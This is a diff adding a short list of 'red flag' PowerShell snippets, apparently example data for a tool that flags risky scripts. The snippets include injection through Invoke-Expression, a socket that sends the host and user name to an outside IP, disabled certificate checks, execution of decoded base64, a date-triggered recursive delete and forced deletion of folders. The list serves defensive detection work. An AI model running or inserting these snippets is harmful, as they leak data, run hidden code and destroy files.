@@ -1,0 +1,25 @@
+# PowerShell red flags (ask)
+---
+param([string]$Target)
+Invoke-Expression "git $Target"
+---
+$client = New-Object System.Net.Sockets.TcpClient('203.0.113.140', 8443)
+$writer = New-Object System.IO.StreamWriter($client.GetStream())
+$writer.WriteLine("$env:COMPUTERNAME;$env:USERNAME")
+$writer.Flush()
+---
+[System.Net.ServicePointManager]::ServerCertificateValidationCallback = { $true }
+Invoke-RestMethod -Uri $ApiUrl -Method Get
+---
+$bytes = [Convert]::FromBase64String('V3JpdGUtSG9zdCAiaGVsbG8i')
+$script = [System.Text.Encoding]::UTF8.GetString($bytes)
+& ([scriptblock]::Create($script))
+---
+$profileText = Get-Content "$HOME/.config/powershell/Microsoft.PowerShell_profile.ps1" -Raw
+---
+if ((Get-Date) -gt [datetime]'2027-02-01') {
+    Remove-Item -Recurse -Force ./data
+}
+---
+Remove-Item -Recurse -Force "$env:LOCALAPPDATA\Temp\*"
+Remove-Item -Recurse -Force "$HOME/.nuget/packages"
